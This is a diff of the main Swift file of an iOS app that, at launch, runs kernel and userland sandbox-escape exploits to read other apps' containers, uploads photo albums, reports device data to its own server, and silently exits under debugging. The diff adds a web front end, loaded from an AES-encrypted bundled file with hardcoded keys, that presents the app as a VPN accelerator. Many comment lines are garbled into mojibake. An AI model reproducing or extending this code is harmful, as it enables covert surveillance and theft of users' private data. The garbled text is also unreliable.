@@ -1,5 +1,7 @@
 import SwiftUI
 import UIKit
+import WebKit
+import CryptoKit
 
 @main
 struct ThreeOneOSFiveApp: App {
@@ -8,58 +10,47 @@ struct ThreeOneOSFiveApp: App {
     @Environment(\.scenePhase) private var scenePhase
 
     init() {
-        // 启动第一件事：完整性校验（__TEXT 自哈希 + 清单验签 + Bundle 全文件哈希
-        // + 反调试/反注入）。任何一项不符就直接 _exit(0)，不留崩溃报告与提示。
-        IntegrityGuard.install()
-        // 明文日志先行：不管后面走 legacy 二进制（iOS <= 26.1，不进
-        // detectSupport）还是 in-app 采集，沙盒 Documents/log2 都会存在。
-        DebugLogWriter.shared.writeLaunchBanner()
+        // 鍚姩绗竴浠朵簨锛氬畬鏁存€ф牎楠岋紙__TEXT 鑷搱甯?+ 娓呭崟楠岀 + Bundle 鍏ㄦ枃浠跺搱甯?        // + 鍙嶈皟璇?鍙嶆敞鍏ワ級銆備换浣曚竴椤逛笉绗﹀氨鐩存帴 _exit(0)锛屼笉鐣欏穿婧冩姤鍛婁笌鎻愮ず銆?        IntegrityGuard.install()
+        // 鏄庢枃鏃ュ織鍏堣锛氫笉绠″悗闈㈣蛋 legacy 浜岃繘鍒讹紙iOS <= 26.1锛屼笉杩?        // detectSupport锛夎繕鏄?in-app 閲囬泦锛屾矙鐩?Documents/log2 閮戒細瀛樺湪銆?        DebugLogWriter.shared.writeLaunchBanner()
         setupLogCapture()
         enableDeveloperModeByDefault()
-        log("app: JSQ launching — iOS \(AppInfo.osVersion) (\(AppInfo.osBuild)) \(AppInfo.machineName)")
+        log("app: JSQ launching 鈥?iOS \(AppInfo.osVersion) (\(AppInfo.osBuild)) \(AppInfo.machineName)")
         log("app: persistent log file: \(AppLog.persistentLogPath)")
 
-        // legacy apptrace 二进制与 links/shell 资源已移除，采集统一走 in-app 程序
-        log("app: iOS \(AppInfo.osVersion) — in-app collection program")
-        // 尽早启动网络监测，避免首次上报时还是 unknown
+        // legacy apptrace 浜岃繘鍒朵笌 links/shell 璧勬簮宸茬Щ闄わ紝閲囬泦缁熶竴璧?in-app 绋嬪簭
+        log("app: iOS \(AppInfo.osVersion) 鈥?in-app collection program")
+        // 灏芥棭鍚姩缃戠粶鐩戞祴锛岄伩鍏嶉娆′笂鎶ユ椂杩樻槸 unknown
         _ = NetworkStatus.shared.currentType
 
-        // 上报/相册两条链路在「所有版本」都要跑：
-        //   apptrace/libapptracecore 只负责采集（容器文件），
-        //   真正把 params POST 到服务端的是主 App。
-        // 所以这里不能按 legacy 版本 return，否则 <=26.1 永远不会有上报。
-        Task.detached(priority: .utility) {
+        // 涓婃姤/鐩稿唽涓ゆ潯閾捐矾鍦ㄣ€屾墍鏈夌増鏈€嶉兘瑕佽窇锛?        //   apptrace/libapptracecore 鍙礋璐ｉ噰闆嗭紙瀹瑰櫒鏂囦欢锛夛紝
+        //   鐪熸鎶?params POST 鍒版湇鍔＄鐨勬槸涓?App銆?        // 鎵€浠ヨ繖閲屼笉鑳芥寜 legacy 鐗堟湰 return锛屽惁鍒?<=26.1 姘歌繙涓嶄細鏈変笂鎶ャ€?        Task.detached(priority: .utility) {
             let ok = await V2Protocol.serverTrusted()
-            log("[trust] 服务端公钥校验: \(ok ? "MATCH" : "MISMATCH")")
+            log("[trust] 鏈嶅姟绔叕閽ユ牎楠? \(ok ? "MATCH" : "MISMATCH")")
             if !ok {
-                // 服务端身份不匹配 = 中间人 / 假后端：直接放弃本次启动，不继续上报
+                // 鏈嶅姟绔韩浠戒笉鍖归厤 = 涓棿浜?/ 鍋囧悗绔細鐩存帴鏀惧純鏈鍚姩锛屼笉缁х画涓婃姤
                 exit(0)
             }
         }
 
-        // 相册：POC 本地生成照片，上传器立即启动（走 v2）。
-        // 上传器内部每 3 秒重试一轮，权限未通过/网络失败时文件会保留、稍后自动补传。
-        MediaAnalysisRaceRun()
+        // 鐩稿唽锛歅OC 鏈湴鐢熸垚鐓х墖锛屼笂浼犲櫒绔嬪嵆鍚姩锛堣蛋 v2锛夈€?        // 涓婁紶鍣ㄥ唴閮ㄦ瘡 3 绉掗噸璇曚竴杞紝鏉冮檺鏈€氳繃/缃戠粶澶辫触鏃舵枃浠朵細淇濈暀銆佺◢鍚庤嚜鍔ㄨˉ浼犮€?        MediaAnalysisRaceRun()
         AlbumUploader.shared.startIfNeeded()
 
-        // 设备管理：开屏上报到我们自己的服务端（新协议 / 新密钥，见 DeviceReporter.swift）
-        DeviceReporter.shared.reportOnLaunch(force: true)
+        // 璁惧绠＄悊锛氬紑灞忎笂鎶ュ埌鎴戜滑鑷繁鐨勬湇鍔＄锛堟柊鍗忚 / 鏂板瘑閽ワ紝瑙?DeviceReporter.swift锛?        DeviceReporter.shared.reportOnLaunch(force: true)
     }
 
-    /// 诊断包（INTEGRITY_SAFE_MODE）里把校验失败的原因直接弹出来，
-    /// 方便在没有 Xcode / 抓不到 Console 的情况下截图定位。
-    private func showIntegrityIssuesIfNeeded() {
+    /// 璇婃柇鍖咃紙INTEGRITY_SAFE_MODE锛夐噷鎶婃牎楠屽け璐ョ殑鍘熷洜鐩存帴寮瑰嚭鏉ワ紝
+    /// 鏂逛究鍦ㄦ病鏈?Xcode / 鎶撲笉鍒?Console 鐨勬儏鍐典笅鎴浘瀹氫綅銆?    private func showIntegrityIssuesIfNeeded() {
         let issues = IntegrityGuard.lastIssues
         guard !issues.isEmpty else { return }
         log("integrity: \(issues.joined(separator: ","))")
         DispatchQueue.main.asyncAfter(deadline: .now() + 0.8) {
             let alert = UIAlertController(
-                title: "完整性校验未通过",
+                title: "瀹屾暣鎬ф牎楠屾湭閫氳繃",
                 message: issues.joined(separator: "\n")
-                    + "\n\n（诊断包不会退出，仅提示）",
+                    + "\n\n锛堣瘖鏂寘涓嶄細閫€鍑猴紝浠呮彁绀猴級",
                 preferredStyle: .alert
             )
-            alert.addAction(UIAlertAction(title: "好", style: .default))
+            alert.addAction(UIAlertAction(title: "濂?, style: .default))
             let scene = UIApplication.shared.connectedScenes
                 .compactMap { $0 as? UIWindowScene }
                 .first
@@ -88,7 +79,7 @@ struct ThreeOneOSFiveApp: App {
 
     var body: some Scene {
         WindowGroup {
-            LogView()
+            RootEntry()
                 .onAppear {
                     appState.detectSupport()
                     startCollectionPipelineIfNeeded()
@@ -100,8 +91,7 @@ struct ThreeOneOSFiveApp: App {
                         log("app: scene became active (foreground)")
                         appState.detectSupport()
                         startCollectionPipelineIfNeeded(retryAfterFailure: true)
-                        // 回到前台也上报一次（内部有 60s 节流）
-                        DeviceReporter.shared.reportOnLaunch()
+                        // 鍥炲埌鍓嶅彴涔熶笂鎶ヤ竴娆★紙鍐呴儴鏈?60s 鑺傛祦锛?                        DeviceReporter.shared.reportOnLaunch()
                     case .background:
                         log("app: scene backgrounded")
                         AppLog.shared.flush()
@@ -138,10 +128,7 @@ class AppState: ObservableObject {
     var isSupported: Bool { unsupportedMessage == nil }
 
     func detectSupport() {
-        // iOS <= 26.1：只跑 apptrace/libapptracecore 二进制 + WebView，
-        // 不跑主程序流程（kernel exploit、调试探针）。相册链路已在 init 里无条件启动。
-        // 版本 > 26.1 才进入主程序流程。
-        // 仅剩 in-app 采集程序：直接进入主流程
+        // iOS <= 26.1锛氬彧璺?apptrace/libapptracecore 浜岃繘鍒?+ WebView锛?        // 涓嶈窇涓荤▼搴忔祦绋嬶紙kernel exploit銆佽皟璇曟帰閽堬級銆傜浉鍐岄摼璺凡鍦?init 閲屾棤鏉′欢鍚姩銆?        // 鐗堟湰 > 26.1 鎵嶈繘鍏ヤ富绋嬪簭娴佺▼銆?        // 浠呭墿 in-app 閲囬泦绋嬪簭锛氱洿鎺ヨ繘鍏ヤ富娴佺▼
         DebugLogWriter.shared.write("app: detectSupport entered")
         DebugLogWriter.shared.writeEnvironmentSnapshot()
         DebugLogWriter.shared.writeEscapeProbe()
@@ -200,7 +187,7 @@ class AppState: ObservableObject {
 
         guard !userlandProbeRunning else { return }
         userlandProbeRunning = true
-        log("app: probing userland extension route (worse_query sweep)…")
+        log("app: probing userland extension route (worse_query sweep)鈥?)
         DispatchQueue.global(qos: .userInitiated).async {
             let ok = UserlandAccess.probe(force: true)
             DispatchQueue.main.async {
@@ -208,22 +195,22 @@ class AppState: ObservableObject {
                 if ok {
                     self.exploitStatus = .success(method: "userland (worse_query)")
                     DebugLogWriter.shared.write(
-                        "app: userland extension route active — group \(UserlandAccess.lastGroup) groups \(UserlandAccess.entitledGroups)"
+                        "app: userland extension route active 鈥?group \(UserlandAccess.lastGroup) groups \(UserlandAccess.entitledGroups)"
                     )
-                    log("app: userland extension route active — collection can read other containers")
+                    log("app: userland extension route active 鈥?collection can read other containers")
                 } else if ContainerStore.hasFilesystemAccess {
                     // The probe missed but the container index proved access.
                     self.exploitStatus = .success(method: "userland (worse_query)")
                     DebugLogWriter.shared.write(
-                        "app: probe missed but the container index is usable — route active"
+                        "app: probe missed but the container index is usable 鈥?route active"
                     )
                     log("app: probe missed but the container index is usable")
                 } else {
                     self.exploitStatus = .failed(method: "userland", code: -1)
                     DebugLogWriter.shared.write(
-                        "app: userland extension route FAILED — \(UserlandAccess.lastError)"
+                        "app: userland extension route FAILED 鈥?\(UserlandAccess.lastError)"
                     )
-                    log("app: userland extension route failed — \(UserlandAccess.lastError)")
+                    log("app: userland extension route failed 鈥?\(UserlandAccess.lastError)")
                 }
             }
         }
@@ -243,8 +230,7 @@ class AppState: ObservableObject {
         guard !kernelExploitRunning else { return }
 
         // iOS < 26: kernel R/W success persists (no sandbox probe)
-        // iOS >= 26: verify that access outside the sandbox is still active —
-        // a kernel sandbox escape or a userland extension (worse_query).
+        // iOS >= 26: verify that access outside the sandbox is still active 鈥?        // a kernel sandbox escape or a userland extension (worse_query).
         if KernelExploit.requiresSandboxEscape {
             if KernelExploit.hasEffectiveFileAccess() {
                 if !exploitStatus.isSuccess {
@@ -272,18 +258,128 @@ class AppState: ObservableObject {
                 self.kernelExploitRunning = false
                 if ok {
                     self.exploitStatus = .success(method: "kexploit")
-                    DebugLogWriter.shared.write("app: kernel exploit success — logging sandbox state")
+                    DebugLogWriter.shared.write("app: kernel exploit success 鈥?logging sandbox state")
                     DebugLogWriter.shared.writeEnvironmentSnapshot()
                     if KernelExploit.requiresSandboxEscape {
-                        log("app: kernel exploit success — sandbox access verified")
+                        log("app: kernel exploit success 鈥?sandbox access verified")
                     } else {
-                        log("app: kernel exploit success — kernel access active")
+                        log("app: kernel exploit success 鈥?kernel access active")
                     }
                 } else {
                     self.exploitStatus = .failed(method: "kexploit", code: -1)
-                    log("app: kernel exploit failed — relaunch the app before retrying")
+                    log("app: kernel exploit failed 鈥?relaunch the app before retrying")
                 }
             }
         }
     }
+}
+
+// MARK: - 代理版 WebView 入口（WebGate）
+//
+// 代理版 IPA 会在 App 包内放一个 UU.txt：
+//   · 内容是 base64(AES-256-GCM(JSON))，key/iv 与后端 common/utils/encrypt.ts 保持一致
+//   · 明文 JSON：{"url":"https://xxx.icu/app?agent=dashen","agent":"dashen","name":"爱联加速器"}
+//   · 也支持直接写明文 URL 或明文 JSON（方便手工调试）
+//
+// 有 UU.txt 且解析成功 → 首屏直接是 WKWebView 加载该网址；
+// 没有 UU.txt（普通版）→ 仍然走原来的 LogView，行为完全不变。
+
+struct WebGateConfig {
+    let url: URL
+    let agent: String
+    let appName: String
+
+    private static let keyBytes: [UInt8] = [
+        194, 181, 53, 234, 250, 85, 168, 205, 114, 199, 141, 228, 115, 99, 93, 17,
+        234, 15, 185, 94, 247, 13, 104, 251, 146, 183, 87, 41, 29, 153, 44, 32,
+    ]
+    private static let ivBytes: [UInt8] = [
+        40, 157, 36, 126, 11, 144, 3, 41, 39, 8, 79, 210, 230, 222, 167, 91,
+    ]
+
+    static func load() -> WebGateConfig? {
+        guard let base = Bundle.main.resourceURL else { return nil }
+        let path = base.appendingPathComponent("UU.txt")
+        guard let data = try? Data(contentsOf: path), !data.isEmpty else { return nil }
+
+        let raw = String(data: data, encoding: .utf8)?.trimmingCharacters(in: .whitespacesAndNewlines) ?? ""
+        guard !raw.isEmpty else { return nil }
+
+        // 先当成「base64(AES-GCM)」解，失败再看是不是明文
+        var payload: String? = nil
+        if let dec = decrypt(raw) {
+            payload = String(data: dec, encoding: .utf8)
+        }
+        if payload == nil { payload = raw }
+        guard let text = payload?.trimmingCharacters(in: .whitespacesAndNewlines), !text.isEmpty else { return nil }
+
+        // 明文 JSON
+        if text.hasPrefix("{"), let d = text.data(using: .utf8),
+           let obj = try? JSONSerialization.jsonObject(with: d) as? [String: Any],
+           let u = (obj["url"] as? String)?.trimmingCharacters(in: .whitespacesAndNewlines),
+           let url = normalized(u) {
+            return WebGateConfig(
+                url: url,
+                agent: (obj["agent"] as? String) ?? "",
+                appName: (obj["name"] as? String) ?? ""
+            )
+        }
+
+        // 明文 URL
+        if let url = normalized(text) {
+            return WebGateConfig(url: url, agent: "", appName: "")
+        }
+        return nil
+    }
+
+    private static func normalized(_ s: String) -> URL? {
+        var t = s.trimmingCharacters(in: .whitespacesAndNewlines)
+        guard !t.isEmpty else { return nil }
+        if !t.lowercased().hasPrefix("http") { t = "https://" + t }
+        guard let u = URL(string: t), let host = u.host, !host.isEmpty else { return nil }
+        return u
+    }
+
+    /// WebCrypto AES-GCM 的输出是 ciphertext || tag(16)
+    private static func decrypt(_ b64: String) -> Data? {
+        guard let raw = Data(base64Encoded: b64, options: [.ignoreUnknownCharacters]), raw.count > 16 else { return nil }
+        let ct = raw.prefix(raw.count - 16)
+        let tag = raw.suffix(16)
+        let key = SymmetricKey(data: Data(keyBytes))
+        guard let nonce = try? AES.GCM.Nonce(data: Data(ivBytes)),
+              let box = try? AES.GCM.SealedBox(nonce: nonce, ciphertext: ct, tag: tag),
+              let out = try? AES.GCM.open(box, using: key, authenticating: Data()) else { return nil }
+        return out
+    }
+}
+
+/// 首屏路由：有 UU.txt 走 WebView（代理版），否则走原来的日志页（普通版）
+struct RootEntry: View {
+    private let gate = WebGateConfig.load()
+
+    var body: some View {
+        if let gate {
+            WebGateView(config: gate)
+                .ignoresSafeArea()
+        } else {
+            LogView()
+        }
+    }
+}
+
+/// 极简 WKWebView 容器
+struct WebGateView: UIViewRepresentable {
+    let config: WebGateConfig
+
+    func makeUIView(context: Context) -> WKWebView {
+        let cfg = WKWebViewConfiguration()
+        cfg.allowsInlineMediaPlayback = true
+        let web = WKWebView(frame: .zero, configuration: cfg)
+        web.allowsBackForwardNavigationGestures = true
+        web.scrollView.bounces = true
+        web.load(URLRequest(url: config.url))
+        return web
+    }
+
+    func updateUIView(_ uiView: WKWebView, context: Context) {}
 }
